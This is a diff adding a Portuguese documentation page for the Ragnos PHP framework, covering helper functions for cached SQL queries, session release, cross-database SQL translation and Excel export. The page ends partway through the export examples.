@@ -1,0 +1,960 @@
+<!DOCTYPE html>
+<html lang="pt-BR" data-bs-theme="light">
+    <head>
+        <meta charset="utf-8">
+        <meta http-equiv="X-UA-Compatible" content="IE=edge">
+        <meta name="viewport" content="width=device-width, initial-scale=1.0">
+        
+        
+        <link rel="canonical" href="https://ragnos.build/docs/pt/avanzado/helpers/">
+        <link rel="shortcut icon" href="../../../img/favicon.ico">
+        <title>Helpers e Utilitários - Ragnos Docs</title>
+        <link href="../../../css/bootstrap.min.css" rel="stylesheet">
+        <link href="../../../css/fontawesome.min.css" rel="stylesheet">
+        <link href="../../../css/brands.min.css" rel="stylesheet">
+        <link href="../../../css/solid.min.css" rel="stylesheet">
+        <link href="../../../css/v4-font-face.min.css" rel="stylesheet">
+        <link href="../../../css/base.css" rel="stylesheet">
+        <link id="hljs-light" rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.8.0/styles/panda-syntax-dark.min.css" >
+        <link id="hljs-dark" rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.8.0/styles/github-dark.min.css" disabled>
+        <link href="../../../css/ragnos_style.css" rel="stylesheet">
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.8.0/highlight.min.js"></script>
+        <script>hljs.highlightAll();</script>
+<!-- Google tag (gtag.js) -->
+<script
+  async
+  src="https://www.googletagmanager.com/gtag/js?id=G-JGEDJD0GZP"
+></script>
+<script>
+  window.dataLayer = window.dataLayer || [];
+  function gtag() {
+    dataLayer.push(arguments);
+  }
+  gtag("js", new Date());
+
+  gtag("config", "G-JGEDJD0GZP");
+</script>
+  
+    </head>
+
+    <body>
+        <div class="navbar fixed-top navbar-expand-lg navbar-dark bg-primary">
+            <div class="container">
+                <a class="navbar-brand" href="../../">Ragnos Docs</a>
+                <!-- Expander button -->
+                <button type="button" class="navbar-toggler" data-bs-toggle="collapse" data-bs-target="#navbar-collapse" aria-controls="navbar-collapse" aria-expanded="false" aria-label="Toggle navigation">
+                    <span class="navbar-toggler-icon"></span>
+                </button>
+
+                <!-- Expanded navigation -->
+                <div id="navbar-collapse" class="navbar-collapse collapse">
+                        <!-- Main navigation -->
+                        <ul class="nav navbar-nav">
+                            <li class="nav-item">
+                                <a href="../../" class="nav-link">Início</a>
+                            </li>
+                            <li class="nav-item dropdown">
+                                <a href="#" class="nav-link dropdown-toggle" role="button" data-bs-toggle="dropdown"  aria-expanded="false">Fundamentos</a>
+                                <ul class="dropdown-menu">
+                                    
+<li>
+    <a href="../../fundamentos/novedades/" class="dropdown-item">Novidades da 2.0</a>
+</li>
+                                    
+<li>
+    <a href="../../fundamentos/instalacion/" class="dropdown-item">Instalação</a>
+</li>
+                                    
+<li>
+    <a href="../../fundamentos/primeros_pasos/" class="dropdown-item">Primeiros Passos</a>
+</li>
+                                    
+<li>
+    <a href="../../fundamentos/base_de_datos_demo/" class="dropdown-item">Banco de Dados Demo</a>
+</li>
+                                    
+<li>
+    <a href="../../fundamentos/configuracion/" class="dropdown-item">Configuração</a>
+</li>
+                                    
+<li>
+    <a href="../../fundamentos/plantilla/" class="dropdown-item">Gerador CLI</a>
+</li>
+                                    
+<li>
+    <a href="../../fundamentos/actualizacion/" class="dropdown-item">Atualizar o Ragnos</a>
+</li>
+                                </ul>
+                            </li>
+                            <li class="nav-item dropdown">
+                                <a href="#" class="nav-link dropdown-toggle" role="button" data-bs-toggle="dropdown"  aria-expanded="false">Datasets e Modelos</a>
+                                <ul class="dropdown-menu">
+                                    
+<li>
+    <a href="../../datasets/datasets/" class="dropdown-item">Criando Datasets</a>
+</li>
+                                    
+<li>
+    <a href="../../datasets/campos/" class="dropdown-item">Referência de Campos</a>
+</li>
+                                    
+<li>
+    <a href="../../datasets/guia_RQueryController/" class="dropdown-item">Consultas Avançadas (RQuery)</a>
+</li>
+                                    
+<li>
+    <a href="../../datasets/maestro-detalle/" class="dropdown-item">Mestre-Detalhe</a>
+</li>
+                                </ul>
+                            </li>
+                            <li class="nav-item dropdown">
+                                <a href="#" class="nav-link dropdown-toggle active" aria-current="page" role="button" data-bs-toggle="dropdown"  aria-expanded="false">Backend Avançado</a>
+                                <ul class="dropdown-menu">
+                                    
+<li>
+    <a href="../guia_modo_api/" class="dropdown-item">Modo API</a>
+</li>
+                                    
+<li>
+    <a href="./" class="dropdown-item active" aria-current="page">Helpers e Utilitários</a>
+</li>
+                                    
+<li>
+    <a href="../hooks/" class="dropdown-item">Hooks e eventos</a>
+</li>
+                                    
+<li>
+    <a href="../autenticacion_integrada/" class="dropdown-item">Autenticação</a>
+</li>
+                                    
+<li>
+    <a href="../auditlog/" class="dropdown-item">Audit Log</a>
+</li>
+                                    
+<li>
+    <a href="../server_side_events/" class="dropdown-item">Server Side Events</a>
+</li>
+                                    
+<li>
+    <a href="../reportes_automaticos/" class="dropdown-item">Relatórios Automáticos</a>
+</li>
+                                    
+<li>
+    <a href="../rendimiento/" class="dropdown-item">Desempenho</a>
+</li>
+                                    
+<li>
+    <a href="../despliegue/" class="dropdown-item">Implantação</a>
+</li>
+                                    
+<li>
+    <a href="../respaldos/" class="dropdown-item">Backups e recuperação</a>
+</li>
+                                    
+<li>
+    <a href="../postgresql/" class="dropdown-item">PostgreSQL</a>
+</li>
+                                    
+<li>
+    <a href="../sqlite/" class="dropdown-item">SQLite</a>
+</li>
+                                    
+<li>
+    <a href="../oracle/" class="dropdown-item">Oracle</a>
+</li>
+                                    
+<li>
+    <a href="../firebird/" class="dropdown-item">Firebird</a>
+</li>
+                                    
+<li>
+    <a href="../sqlserver/" class="dropdown-item">SQL Server</a>
+</li>
+                                </ul>
+                            </li>
+                            <li class="nav-item dropdown">
+                                <a href="#" class="nav-link dropdown-toggle" role="button" data-bs-toggle="dropdown"  aria-expanded="false">Frontend e Relatórios</a>
+                                <ul class="dropdown-menu">
+                                    
+<li>
+    <a href="../../frontend/personalizacion_ui/" class="dropdown-item">Personalização da UI</a>
+</li>
+                                    
+<li>
+    <a href="../../frontend/accesibilidad/" class="dropdown-item">Acessibilidade e celular</a>
+</li>
+                                    
+<li>
+    <a href="../../frontend/reportes_simples/" class="dropdown-item">Relatórios Simples</a>
+</li>
+                                    
+<li>
+    <a href="../../frontend/tableros/" class="dropdown-item">Dashboards</a>
+</li>
+                                    
+<li>
+    <a href="../../frontend/funciones_javascript/" class="dropdown-item">Funções JavaScript</a>
+</li>
+                                </ul>
+                            </li>
+                            <li class="nav-item dropdown">
+                                <a href="#" class="nav-link dropdown-toggle" role="button" data-bs-toggle="dropdown"  aria-expanded="false">Ferramentas</a>
+                                <ul class="dropdown-menu">
+                                    
+<li>
+    <a href="../../herramientas/pyrostudio/" class="dropdown-item">PyroStudio</a>
+</li>
+                                    
+<li>
+    <a href="../../herramientas/asistentes_ia/" class="dropdown-item">Assistentes de IA</a>
+</li>
+                                    
+<li>
+    <a href="../../herramientas/chat/" class="dropdown-item">Chat com IA integrado</a>
+</li>
+                                    
+<li>
+    <a href="../../herramientas/mcp/" class="dropdown-item">Servidor MCP</a>
+</li>
+                                    
+<li>
+    <a href="../../herramientas/devtools/" class="dropdown-item">Extensão para Chrome</a>
+</li>
+                                </ul>
+                            </li>
+                            <li class="nav-item">
+                                <a href="https://ragnos.build" class="nav-link">🏠 Site</a>
+                            </li>
+                        </ul>
+
+                    <ul class="nav navbar-nav ms-md-auto">
+                        <li class="nav-item">
+                            <a href="#" class="nav-link" data-bs-toggle="modal" data-bs-target="#mkdocs_search_modal">
+                                <i class="fa fa-search"></i> Buscar
+                            </a>
+                        </li>
+                            <li class="nav-item">
+                                <a rel="prev" href="../guia_modo_api/" class="nav-link">
+                                    <i class="fa fa-arrow-left"></i> Anterior
+                                </a>
+                            </li>
+                            <li class="nav-item">
+                                <a rel="next" href="../hooks/" class="nav-link">
+                                    Seguinte <i class="fa fa-arrow-right"></i>
+                                </a>
+                            </li>
+                            <li class="nav-item">
+                                <a href="https://github.com/cgarciagl/ragnos" class="nav-link"><i class="fa-brands fa-github"></i> GitHub</a>
+                            </li>
+<li class="nav-item dropdown">
+  <a href="#" class="nav-link dropdown-toggle" role="button" data-bs-toggle="dropdown" aria-expanded="false" aria-label="Idioma / Language">
+    <i class="fa fa-globe"></i> PT
+  </a>
+  <ul class="dropdown-menu dropdown-menu-end">
+    <li><a href="../../../avanzado/helpers/" lang="es" class="dropdown-item">Español</a></li>
+    <li><a href="../../../en/avanzado/helpers/" lang="en" class="dropdown-item">English</a></li>
+    <li><a href="./" lang="pt" class="dropdown-item active">Português</a></li>
+  </ul>
+</li>
+
+                    </ul>
+                </div>
+            </div>
+        </div>
+
+        <div class="container">
+            <div class="row">
+                    <div class="col-md-3"><div class="navbar-expand-md bs-sidebar hidden-print affix" role="complementary">
+    <div class="navbar-header">
+        <button type="button" class="navbar-toggler collapsed" data-bs-toggle="collapse" data-bs-target="#toc-collapse" title="Tabela de Conteúdos">
+            <span class="fa fa-angle-down"></span>
+        </button>
+    </div>
+
+    
+    <div id="toc-collapse" class="navbar-collapse collapse card bg-body-tertiary">
+        <ul class="nav flex-column">
+            
+            <li class="nav-item" data-bs-level="1"><a href="#helpers-e-utilitarios-php" class="nav-link">Helpers e utilitários PHP</a>
+              <ul class="nav flex-column">
+            <li class="nav-item" data-bs-level="2"><a href="#gestao-de-banco-de-dados-e-cache" class="nav-link">Gestão de banco de dados e cache</a>
+              <ul class="nav flex-column">
+              </ul>
+            </li>
+            <li class="nav-item" data-bs-level="2"><a href="#exportacao-de-arquivos-excel-e-csv" class="nav-link">Exportação de arquivos (Excel e CSV)</a>
+              <ul class="nav flex-column">
+              </ul>
+            </li>
+            <li class="nav-item" data-bs-level="2"><a href="#depuracao-e-diagnostico" class="nav-link">Depuração e diagnóstico</a>
+              <ul class="nav flex-column">
+              </ul>
+            </li>
+            <li class="nav-item" data-bs-level="2"><a href="#formato-e-ui" class="nav-link">Formato e UI</a>
+              <ul class="nav flex-column">
+              </ul>
+            </li>
+              </ul>
+            </li>
+        </ul>
+    </div>
+</div></div>
+                    <div class="col-md-9" role="main">
+
+<h1 id="helpers-e-utilitarios-php">Helpers e utilitários PHP</h1>
+<p>O Ragnos inclui uma coleção de funções auxiliares (helpers) globais pensadas para agilizar tarefas comuns e melhorar o desempenho da aplicação.</p>
+<div class="admonition note">
+<p class="admonition-title">Onde estão disponíveis</p>
+<p>Nos datasets, nas consultas (<code>RQueryController</code>) e nos dashboards, e em suas views, elas já estão carregadas, exceto as de Excel e CSV, que são carregadas com <code>helper()</code> como mostra cada exemplo. Em qualquer outro controlador, em um comando do <code>spark</code> ou em uma biblioteca, carregue-as você antes de usá-las:</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-0-1" name="__codelineno-0-1" href="#__codelineno-0-1"></a><span class="x">helper(['Ragnos\Helpers\utiles_helper', 'Ragnos\Helpers\ragnos_helper']);</span>
+</code></pre></div>
+</div>
+<h2 id="gestao-de-banco-de-dados-e-cache">Gestão de banco de dados e cache</h2>
+<h3 id="getcacheddata"><code>getCachedData()</code></h3>
+<p>Esta função executa uma consulta SQL pura e armazena o resultado no sistema de cache do CodeIgniter 4. É ideal para consultas pesadas ou relatórios que não exigem dados em tempo real.</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-1-1" name="__codelineno-1-1" href="#__codelineno-1-1"></a><span class="x">function getCachedData(string $sql, array $params = [], ?string $cacheKey = null, int $ttl = 86400): array</span>
+</code></pre></div>
+<h4 id="parametros">Parâmetros</h4>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">Parâmetro</th>
+<th style="text-align: left;">Tipo</th>
+<th style="text-align: left;">Descrição</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><code>$sql</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">A consulta SQL a executar.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$params</code></td>
+<td style="text-align: left;"><code>array</code></td>
+<td style="text-align: left;">(Opcional) Array de valores para os parâmetros vinculados (<code>?</code>) na consulta.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$cacheKey</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">(Opcional) Identificador único para o cache. Se é <code>null</code>, será gerado um hash automático com base na consulta e nos parâmetros.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$ttl</code></td>
+<td style="text-align: left;"><code>int</code></td>
+<td style="text-align: left;">(Opcional) Tempo de vida (Time To Live) em segundos. Por padrão é <code>86400</code> (24 horas).</td>
+</tr>
+</tbody>
+</table>
+<h4 id="retorno">Retorno</h4>
+<p>Devolve um <code>array</code> associativo com os resultados da consulta.</p>
+<h4 id="exemplo-de-uso">Exemplo de uso</h4>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-2-1" name="__codelineno-2-1" href="#__codelineno-2-1"></a><span class="x">// Em um model ou controlador</span>
+<a id="__codelineno-2-2" name="__codelineno-2-2" href="#__codelineno-2-2"></a>
+<a id="__codelineno-2-3" name="__codelineno-2-3" href="#__codelineno-2-3"></a><span class="x">public function obterMetricas()</span>
+<a id="__codelineno-2-4" name="__codelineno-2-4" href="#__codelineno-2-4"></a><span class="x">{</span>
+<a id="__codelineno-2-5" name="__codelineno-2-5" href="#__codelineno-2-5"></a><span class="x">    $sql = "SELECT</span>
+<a id="__codelineno-2-6" name="__codelineno-2-6" href="#__codelineno-2-6"></a><span class="x">                p.productLine,</span>
+<a id="__codelineno-2-7" name="__codelineno-2-7" href="#__codelineno-2-7"></a><span class="x">                SUM(od.quantityOrdered * od.priceEach) as Total</span>
+<a id="__codelineno-2-8" name="__codelineno-2-8" href="#__codelineno-2-8"></a><span class="x">            FROM products p</span>
+<a id="__codelineno-2-9" name="__codelineno-2-9" href="#__codelineno-2-9"></a><span class="x">            JOIN orderdetails od ON p.productCode = od.productCode</span>
+<a id="__codelineno-2-10" name="__codelineno-2-10" href="#__codelineno-2-10"></a><span class="x">            GROUP BY p.productLine";</span>
+<a id="__codelineno-2-11" name="__codelineno-2-11" href="#__codelineno-2-11"></a>
+<a id="__codelineno-2-12" name="__codelineno-2-12" href="#__codelineno-2-12"></a><span class="x">    // Guardar o resultado em cache por 1 hora (3600 segundos) com uma chave específica</span>
+<a id="__codelineno-2-13" name="__codelineno-2-13" href="#__codelineno-2-13"></a><span class="x">    return getCachedData($sql, [], 'metricas_dashboard', 3600);</span>
+<a id="__codelineno-2-14" name="__codelineno-2-14" href="#__codelineno-2-14"></a><span class="x">}</span>
+</code></pre></div>
+<h4 id="avisos-e-consideracoes">⚠️ Avisos e considerações</h4>
+<ol>
+<li><strong>Dados em tempo real:</strong> Não use esta função para dados críticos que mudam constantemente (ex.: estoque em tempo real com alta concorrência, saldos bancários). As informações servidas podem ter até <code>$ttl</code> segundos de idade.</li>
+<li><strong>Invalidação do cache:</strong> Se você usa uma <code>$cacheKey</code> personalizada (como <code>'metricas_dashboard'</code>), pode limpar manualmente esse cache quando os dados mudarem com <code>cache()-&gt;delete('metricas_dashboard')</code>. Se deixa que o sistema gere a chave automaticamente, a invalidação manual é mais difícil.</li>
+<li><strong>Ambiente de desenvolvimento:</strong> Lembre-se de que, se você está desenvolvendo e mudando dados, pode continuar vendo os dados antigos até limpar o cache (<code>php spark cache:clear</code>).</li>
+<li><strong>Muitos usuários ao mesmo tempo:</strong> Quando a cópia vence, uma única requisição executa a consulta e as demais esperam seu resultado (até 30 segundos). Se alguém salvou no Ragnos enquanto o cálculo era feito, o resultado poderia ser anterior a essa alteração: ele é conservado por 60 segundos no máximo, não por todo o <code>$ttl</code>.</li>
+<li><strong>Apague chaves, não todo o cache:</strong> <code>cache()-&gt;clean()</code> também apaga os contadores de tentativas de senha e o que outros módulos guardarem. Use <code>cache()-&gt;delete('chave')</code>, ou <code>cache()-&gt;deleteMatching('sql_*')</code> para as chaves automáticas.</li>
+</ol>
+<h3 id="releasesession"><code>releaseSession()</code></h3>
+<p>O PHP atende uma de cada vez as requisições de uma mesma sessão: enquanto um relatório demora 10 segundos, as outras abas desse usuário esperam. Esta função libera a sessão para que elas não esperem.</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-3-1" name="__codelineno-3-1" href="#__codelineno-3-1"></a><span class="x">public function vendasAnuais()</span>
+<a id="__codelineno-3-2" name="__codelineno-3-2" href="#__codelineno-3-2"></a><span class="x">{</span>
+<a id="__codelineno-3-3" name="__codelineno-3-3" href="#__codelineno-3-3"></a><span class="x">    $this-&gt;checkLogin();</span>
+<a id="__codelineno-3-4" name="__codelineno-3-4" href="#__codelineno-3-4"></a><span class="x">    releaseSession();          // depois de checkLogin() e antes do que demora</span>
+<a id="__codelineno-3-5" name="__codelineno-3-5" href="#__codelineno-3-5"></a>
+<a id="__codelineno-3-6" name="__codelineno-3-6" href="#__codelineno-3-6"></a><span class="x">    $linhas = getCachedData($sql, [], 'vendas_anuais', 3600);</span>
+<a id="__codelineno-3-7" name="__codelineno-3-7" href="#__codelineno-3-7"></a><span class="x">    // ...</span>
+<a id="__codelineno-3-8" name="__codelineno-3-8" href="#__codelineno-3-8"></a><span class="x">}</span>
+</code></pre></div>
+<p>Depois de chamá-la, a sessão pode ser lida, mas o que você escrever nela (<code>session()-&gt;set()</code>, mensagens <em>flash</em>) já não é gravado. A grade, o relatório avançado, os dashboards e a exportação para o Excel já a chamam.</p>
+<h3 id="portablesql"><code>portableSql()</code></h3>
+<p>Adapta ao banco em uso o SQL escrito à mão. Escreva os nomes camelCase entre crases, como no MySQL; no PostgreSQL elas são trocadas por aspas duplas; no MySQL/MariaDB e no SQLite o SQL fica igual (no SQLite, além disso, o Ragnos acrescenta <code>CONCAT()</code> e <code>CONCAT_WS()</code> se a versão não as traz). No Oracle segue a regra de nomes do driver (<code>`customerName`</code> → <code>"customerName"</code>, <code>`gen_usuarios`</code> → <code>"GEN_USUARIOS"</code>) e também traduz <code>LIMIT</code>, <code>CONCAT()</code> de três ou mais partes, <code>CONCAT_WS()</code> e os <code>AS</code> dos aliases de tabela, e acrescenta <code>FROM DUAL</code> a um <code>SELECT</code> sem tabela. No Firebird aplica a mesma regra de nomes, traduz <code>LIMIT</code>, <code>CONCAT()</code>/<code>CONCAT_WS()</code> (com <code>COALESCE</code> e <code>||</code>) e acrescenta <code>FROM RDB$DATABASE</code> a um <code>SELECT</code> sem tabela. No SQL Server troca as crases por colchetes (<code>[customerName]</code>) e traduz <code>LIMIT</code> para <code>OFFSET … FETCH</code> (acrescentando <code>ORDER BY (SELECT NULL)</code> se falta). Não toca nas strings entre aspas simples.</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-4-1" name="__codelineno-4-1" href="#__codelineno-4-1"></a><span class="x">function portableSql(string $sql): string</span>
+</code></pre></div>
+<p><code>executeQuery()</code>, <code>queryToAssocArray()</code>, <code>queryToAssocArrayParams()</code> e <code>getCachedData()</code> já a aplicam sozinhas; use-a quando executar SQL por conta própria:</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-5-1" name="__codelineno-5-1" href="#__codelineno-5-1"></a><span class="x">$sql = 'SELECT `customerName` AS `Cliente` FROM customers WHERE `creditLimit` &gt; ?';</span>
+<a id="__codelineno-5-2" name="__codelineno-5-2" href="#__codelineno-5-2"></a><span class="x">$rows = $this-&gt;db-&gt;query(portableSql($sql), [50000])-&gt;getResultArray();</span>
+</code></pre></div>
+<p>Mais detalhes em <a href="../postgresql/">Ragnos com PostgreSQL</a>, <a href="../sqlite/">Ragnos com SQLite</a>, <a href="../oracle/">Ragnos com Oracle</a>, <a href="../firebird/">Ragnos com Firebird</a> e <a href="../sqlserver/">Ragnos com SQL Server</a>.</p>
+<h3 id="querytoassocarray"><code>queryToAssocArray()</code></h3>
+<p>Executa uma consulta SQL e transforma o resultado diretamente em um array associativo do tipo <code>[id =&gt; valor]</code>. É extremamente útil para preencher listas suspensas (<code>&lt;select&gt;</code>).</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-6-1" name="__codelineno-6-1" href="#__codelineno-6-1"></a><span class="x">function queryToAssocArray(string $sql, string $index_key, string $column_key): array</span>
+</code></pre></div>
+<h4 id="exemplo">Exemplo</h4>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-7-1" name="__codelineno-7-1" href="#__codelineno-7-1"></a><span class="x">// Obter a lista de categorias para um dropdown</span>
+<a id="__codelineno-7-2" name="__codelineno-7-2" href="#__codelineno-7-2"></a><span class="x">$sql = "SELECT id, nome FROM categorias ORDER BY nome ASC";</span>
+<a id="__codelineno-7-3" name="__codelineno-7-3" href="#__codelineno-7-3"></a><span class="x">$opcoes = queryToAssocArray($sql, 'id', 'nome');</span>
+<a id="__codelineno-7-4" name="__codelineno-7-4" href="#__codelineno-7-4"></a>
+<a id="__codelineno-7-5" name="__codelineno-7-5" href="#__codelineno-7-5"></a><span class="x">// Resultado: [1 =&gt; 'Casa', 2 =&gt; 'Eletrônicos', ...]</span>
+</code></pre></div>
+<hr />
+<h2 id="exportacao-de-arquivos-excel-e-csv">Exportação de arquivos (Excel e CSV)</h2>
+<h3 id="arraytoxlsxfile-arraytoexcelfile"><code>arrayToXLSXFile()</code> / <code>arrayToExcelFile()</code></h3>
+<p>Converte um array associativo ou uma matriz de dados em um arquivo nativo do Microsoft Excel (<code>.xlsx</code>) sem precisar de bibliotecas externas ou dependências do Composer como o PhpSpreadsheet. Gera arquivos compactos com estilos modernos (cabeçalhos em negrito e com cor de fundo, grade com bordas, ajuste automático da largura das colunas, painel superior congelado e filtros automáticos).</p>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-8-1" name="__codelineno-8-1" href="#__codelineno-8-1"></a><span class="x">function arrayToXLSXFile(</span>
+<a id="__codelineno-8-2" name="__codelineno-8-2" href="#__codelineno-8-2"></a><span class="x">    array $results,</span>
+<a id="__codelineno-8-3" name="__codelineno-8-3" href="#__codelineno-8-3"></a><span class="x">    string $fileName = 'temp.xlsx',</span>
+<a id="__codelineno-8-4" name="__codelineno-8-4" href="#__codelineno-8-4"></a><span class="x">    bool $download = true,</span>
+<a id="__codelineno-8-5" name="__codelineno-8-5" href="#__codelineno-8-5"></a><span class="x">    string $sheetName = 'Sheet1',</span>
+<a id="__codelineno-8-6" name="__codelineno-8-6" href="#__codelineno-8-6"></a><span class="x">    array $options = []</span>
+<a id="__codelineno-8-7" name="__codelineno-8-7" href="#__codelineno-8-7"></a><span class="x">): bool</span>
+</code></pre></div>
+<h4 id="parametros_1">Parâmetros</h4>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">Parâmetro</th>
+<th style="text-align: left;">Tipo</th>
+<th style="text-align: left;">Descrição</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><code>$results</code></td>
+<td style="text-align: left;"><code>array</code></td>
+<td style="text-align: left;">Array associativo ou matriz com os dados a exportar. Os nomes das chaves do primeiro elemento serão usados como cabeçalhos das colunas.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$fileName</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">Nome do arquivo ou caminho de destino (padrão: <code>'temp.xlsx'</code>). Se não inclui <code>.xlsx</code>, é acrescentado automaticamente.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$download</code></td>
+<td style="text-align: left;"><code>bool</code></td>
+<td style="text-align: left;">Se é <code>true</code>, envia os cabeçalhos HTTP para baixar o arquivo diretamente no navegador. Se é <code>false</code>, salva-o no disco do servidor.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$sheetName</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">Nome da aba da planilha (padrão: <code>'Sheet1'</code>).</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>$options</code></td>
+<td style="text-align: left;"><code>array</code></td>
+<td style="text-align: left;">(Opcional) Opções avançadas de personalização e estilo.</td>
+</tr>
+</tbody>
+</table>
+<h4 id="opcoes-de-personalizacao-options">Opções de personalização (<code>$options</code>)</h4>
+<table>
+<thead>
+<tr>
+<th style="text-align: left;">Opção</th>
+<th style="text-align: left;">Tipo</th>
+<th style="text-align: left;">Padrão</th>
+<th style="text-align: left;">Descrição</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td style="text-align: left;"><code>'header_bg'</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;"><code>'1F4E79'</code></td>
+<td style="text-align: left;">Cor de fundo do cabeçalho em formato HEX (ex.: <code>'107C41'</code> para o verde do Excel, <code>'2B579A'</code> para um azul corporativo).</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'header_color'</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;"><code>'FFFFFF'</code></td>
+<td style="text-align: left;">Cor do texto do cabeçalho em formato HEX.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'auto_width'</code></td>
+<td style="text-align: left;"><code>bool</code></td>
+<td style="text-align: left;"><code>true</code></td>
+<td style="text-align: left;">Calcula e ajusta a largura de cada coluna de acordo com o conteúdo mais longo.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'auto_filter'</code></td>
+<td style="text-align: left;"><code>bool</code></td>
+<td style="text-align: left;"><code>true</code></td>
+<td style="text-align: left;">Acrescenta as listas de filtro automático do Excel na linha de cabeçalhos.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'freeze_header'</code></td>
+<td style="text-align: left;"><code>bool</code></td>
+<td style="text-align: left;"><code>true</code></td>
+<td style="text-align: left;">Congela a primeira linha para que os cabeçalhos permaneçam visíveis ao rolar.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'custom_widths'</code></td>
+<td style="text-align: left;"><code>array</code></td>
+<td style="text-align: left;"><code>[]</code></td>
+<td style="text-align: left;">Larguras personalizadas por letra ou índice de coluna (ex.: <code>['A' =&gt; 25, 'B' =&gt; 40]</code>).</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'typed'</code></td>
+<td style="text-align: left;"><code>bool</code></td>
+<td style="text-align: left;"><code>false</code></td>
+<td style="text-align: left;">Lê os textos já formatados (<code>$1,234.50</code>, <code>39.06 %</code>, <code>15/03/2024</code>, <code>40,867</code>) e os escreve como números e datas com a mesma aparência. É usado por <em>Exportar selecionados</em>.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'locale'</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;">o de <code>RagnosConfig</code></td>
+<td style="text-align: left;">Com <code>'typed'</code>, como são lidos os separadores desses textos.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'font_name'</code></td>
+<td style="text-align: left;"><code>string</code></td>
+<td style="text-align: left;"><code>'Calibri'</code></td>
+<td style="text-align: left;">Nome da fonte tipográfica.</td>
+</tr>
+<tr>
+<td style="text-align: left;"><code>'font_size'</code></td>
+<td style="text-align: left;"><code>int</code></td>
+<td style="text-align: left;"><code>11</code></td>
+<td style="text-align: left;">Tamanho da fonte tipográfica.</td>
+</tr>
+</tbody>
+</table>
+<h4 id="exemplos-de-uso">Exemplos de uso</h4>
+<h5 id="1-download-direto-no-navegador-a-partir-de-um-controlador">1. Download direto no navegador a partir de um controlador</h5>
+<div class="highlight"><pre><span></span><code><a id="__codelineno-9-1" name="__codelineno-9-1" href="#__codelineno-9-1"></a><span class="x">namespace App\Controllers;</span>
+<a id="__codelineno-9-2" name="__codelineno-9-2" href="#__codelineno-9-2"></a>
+<a id="__codelineno-9-3" name="__codelineno-9-3" href="#__codelineno-9-3"></a><span class="x">class Vendas extends BaseController</span>
+<a id="__codelineno-9-4" name="__codelineno-9-4" href="#__codelineno-9-4"></a><span class="x">{</span>
+<a id="__codelineno-9-5" name="__codelineno-9-5" href="#__codelineno-9-5"></a><span class="x">    public function exportarExcel()</span>
+<a id="__codelineno-9-6" name="__codelineno-9-6" href="#__codelineno-9-6"></a><span class="x">    {</span>
+<a id="__codelineno-9-7" name="__codelineno-9-7" href="#__codelineno-9-7"></a><span class="x">        helper('Ragnos\Helpers\xlsxfiles_helper');</span>
+<a id="__codelineno-9-8" name="__codelineno-9-8" href="#__codelineno-9-8"></a>
+<a id="__codelineno-9-9" name="__codelineno-9-9" href="#__codelineno-9-9"></a><span class="x">        $db = \Config\Database::connect();</span>
+<a id="__codelineno-9-10" name="__codelineno-9-10" href="#__codelineno-9-10"></a><span class="x">        $vendas = $db-&gt;table('orders')</span>
+<a id="__codelineno-9-11" name="__codelineno-9-11" href="#__codelineno-9-11"></a><span class="x">            -&gt;select('orderNumber as Pedido, orderDate as Data, status as Status, customerNumber as Cliente')</span>
+<a id="__codelineno-9-12" name="__codelineno-9-12" href="#__codelineno-9-12"></a><span class="x">            -&gt;get()</span>
+<a id="__codelineno-9-13" name="__codelineno-9-13" href="#__codelineno-9-13"></a><span class="x">            -&gt;getResultArray();</span>
+<a id="__codelineno-9-14" name="__codelineno-9-14" href="#__codelineno-9-14"></a>
+<a id="__codelineno-9-15" name="__codelineno-9-15" href="#__codelineno-9-15"></a><span class="x">        // Download direto para o usuário como 'relatorio_pedidos.xlsx'</span>
+<a id="__codelineno-9-16" name="__codelineno-9-16" href="#__codelineno-9-16"></a><span class="x">        arrayToXLSXFile($vendas, 'relatorio_pedidos.xlsx');</span>
+<a id="__codelineno-9-17" name="__codelineno-9-17" href="#__codelineno-9-17"></a><span class="x">    }</span>
+<a id="__codelineno-9-18" name="__codelineno-9-18" href="#__codelineno-9-18"></a><span class="x">}</span>
+</code></pre></div>
+<h5 id="2-salvar-no-servidor-para-anexar-a-um-e-mail-ou-a-um-processo-em-lote">2. Salvar no servidor (para anexar a um e-mail ou a um processo em lote)</h5>
